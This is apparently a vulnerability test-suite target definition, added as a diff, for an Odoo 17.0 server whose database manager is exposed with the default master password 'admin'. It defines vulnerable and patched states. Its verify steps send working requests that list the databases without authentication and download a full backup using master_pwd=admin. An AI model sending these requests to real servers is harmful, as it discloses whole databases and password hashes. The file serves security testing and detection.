@@ -1,0 +1,129 @@
+apiVersion: vulnsuite/v1
+kind: Target
+
+metadata:
+  id: odoo-database-manager-exposure
+  summary: >-
+    Odoo 17.0 Community whose database manager at /web/database/manager is
+    reachable and whose master password was never set, so it is the built-in
+    default admin. Anyone who reaches the web port can list the databases
+    without logging in and, with the master password admin, download a full
+    backup (SQL dump plus filestore: every record, password hash and
+    attachment), duplicate, drop, restore or create databases (CWE-1188,
+    CWE-306). The patched state is the same image with list_db = False and a
+    long random admin_passwd in odoo.conf, nothing else. Verified benignly by
+    listing the one seeded database and downloading a backup of it; nothing
+    is dropped, created or changed.
+  vuln_refs: [VS-MISCONF-ODOO-DATABASE-MANAGER-EXPOSURE]
+  cwe: [CWE-1188, CWE-306]
+  severity: critical
+  class: [misconfig, exposure]
+  tags: [odoo, python, erp, database-manager, default-credentials, backup-disclosure, misconfiguration, config-axis, needs-db, unauth, multi-arch]
+  references:
+    - https://www.odoo.com/documentation/17.0/administration/on_premise/deploy.html#database-manager-security
+    - https://www.odoo.com/documentation/17.0/developer/reference/cli.html#cmdoption-odoo-bin-no-database-list
+    - https://github.com/odoo/odoo/blob/17.0/addons/web/controllers/database.py
+    - https://github.com/odoo/odoo/blob/17.0/odoo/service/db.py
+    - https://hub.docker.com/_/odoo
+    - https://cwe.mitre.org/data/definitions/1188.html
+  maintainer: ruzfi
+  added: "2026-12-25"
+  fidelity: real
+  detection: scanner
+  detected_by: ["nuclei:odoo-unprotected-database", "nuclei:odoo-database-manager"]
+  verified_on:
+    date: "2026-12-25"
+    vulnsuite: v0.9.4
+    host: linux/arm64
+    states: [vulnerable, patched]
+
+requires:
+  arch: [amd64, arm64]
+
+base:
+  kind: image
+  image: odoo:17.0-20260908
+  digest: sha256:8779f8157ddcc37b84014c94646073f46fd4ad776b7a5d95fc3b0dc73a24a8fa
+
+service:
+  ports:
+    - { container: 8069, protocol: http }
+  environment:
+    HOST: db
+    USER: odoo
+    PASSWORD: vs-db-odoo
+  sidecars:
+    - name: db
+      image: postgres:16
+      digest: sha256:8c56a5f8982cf54400049fdfa1887ac6c3894f9a3c2e1c96646a69a7b9751084
+      environment:
+        POSTGRES_DB: postgres
+        POSTGRES_USER: odoo
+        POSTGRES_PASSWORD: vs-db-odoo
+  healthcheck:
+    http: { path: /web/health, status: 200 }
+    timeout: 120s
+
+states:
+  vulnerable:
+    overlay:
+      - { src: files/common/vs-seed.sh, dest: /opt/vulnsuite/vs-seed.sh }
+      - { src: files/common/vs-probe.py, dest: /opt/vulnsuite/vs-probe.py }
+    seed:
+      - run: "sh /opt/vulnsuite/vs-seed.sh"
+    verify:
+      - http:
+          method: POST
+          path: /web/database/list
+          headers: { Content-Type: application/json }
+          body: '{"jsonrpc":"2.0","method":"call","params":{}}'
+          status: 200
+          body_matches: '"result": \["vsdb"\]'
+      - http:
+          method: POST
+          path: /web/database/backup
+          headers: { Content-Type: application/x-www-form-urlencoded }
+          body: "master_pwd=admin&name=vsdb&backup_format=dump"
+          status: 200
+          header_matches: { Content-Disposition: 'vsdb_[0-9_-]+\.dump' }
+          body_matches: '^PGDMP'
+      - exec:
+          run: "python3 /opt/vulnsuite/vs-probe.py admin Vs-4wN8cT2yKd6Rb9Mf3Qs7"
+          expect_exit: 0
+          stdout_matches: '^config: list_db=True master_password_is_admin=True\nlist: \["vsdb"\]\nbackup: zip archive, attachment=yes, manifest db_name=vsdb version=17\.0-20260908, dump\.sql res_users=yes, filestore seeded_note=1\nlogin: admin uid=2 is_admin=True\n?$'
+          timeout: 120
+  patched:
+    overlay:
+      - { src: files/common/vs-seed.sh, dest: /opt/vulnsuite/vs-seed.sh }
+      - { src: files/common/vs-probe.py, dest: /opt/vulnsuite/vs-probe.py }
+      - { src: files/patched/odoo.conf, dest: /etc/odoo/odoo.conf }
+    seed:
+      - run: "sh /opt/vulnsuite/vs-seed.sh"
+    verify:
+      - http:
+          method: POST
+          path: /web/database/list
+          headers: { Content-Type: application/json }
+          body: '{"jsonrpc":"2.0","method":"call","params":{}}'
+          status: 200
+          body_matches: '"name": "odoo\.exceptions\.AccessDenied"'
+          body_absent: 'vsdb|"result"'
+      - http:
+          method: POST
+          path: /web/database/backup
+          headers: { Content-Type: application/x-www-form-urlencoded }
+          body: "master_pwd=admin&name=vsdb&backup_format=dump"
+          status: 200
+          header_absent: [Content-Disposition]
+          body_matches: 'Database backup error: Access Denied'
+          body_absent: '^PGDMP'
+      - exec:
+          run: "python3 /opt/vulnsuite/vs-probe.py admin Vs-4wN8cT2yKd6Rb9Mf3Qs7"
+          expect_exit: 0
+          stdout_matches: '^config: list_db=False master_password_is_admin=False\nlist: refused \(odoo\.exceptions\.AccessDenied\)\nbackup: refused \(Access Denied\)\nlogin: admin uid=2 is_admin=True\n?$'
+          timeout: 120
+      - exec:
+          run: "python3 /opt/vulnsuite/vs-probe.py Vs-9tQ4mX7kLr2Zp6Hw8Jc3 Vs-4wN8cT2yKd6Rb9Mf3Qs7"
+          expect_exit: 0
+          stdout_matches: '^config: list_db=False master_password_is_admin=False\nlist: refused \(odoo\.exceptions\.AccessDenied\)\nbackup: refused \(Access Denied\)\nlogin: admin uid=2 is_admin=True\n?$'
+          timeout: 120
